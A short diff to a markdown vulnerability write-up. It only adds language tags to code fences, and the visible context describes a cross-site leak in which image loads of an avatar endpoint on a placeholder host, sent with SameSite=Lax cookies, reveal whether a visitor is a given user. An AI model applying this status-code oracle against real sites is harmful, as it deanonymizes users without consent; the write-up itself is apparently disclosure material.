@@ -46,7 +46,7 @@ Cookie: session=<bob-token>
 
 ### Step 2: Confirm Cross-Origin Cookie Transmission
 
-```
+```text
 Set-Cookie: session=abc123; SameSite=Lax; Secure; HttpOnly
 ```
 
@@ -113,7 +113,7 @@ Chain: status code oracle → ownership confirmation → identifier-to-account l
 
 ## Example Requests and Responses
 
-```
+```http
 GET /api/users/alice/avatar HTTP/1.1
 Host: target.example.com
 Cookie: session=<victim-session>   ← sent automatically (SameSite=Lax)
@@ -124,7 +124,7 @@ Sec-Fetch-Mode: no-cors
 
 Victim IS `alice`:
 
-```
+```http
 HTTP/1.1 200 OK
 Content-Type: image/png
 → img.onload fires → oracle returns true
@@ -132,7 +132,7 @@ Content-Type: image/png
 
 Victim is NOT `alice`:
 
-```
+```http
 HTTP/1.1 403 Forbidden
 → img.onerror fires → oracle returns false
 ```
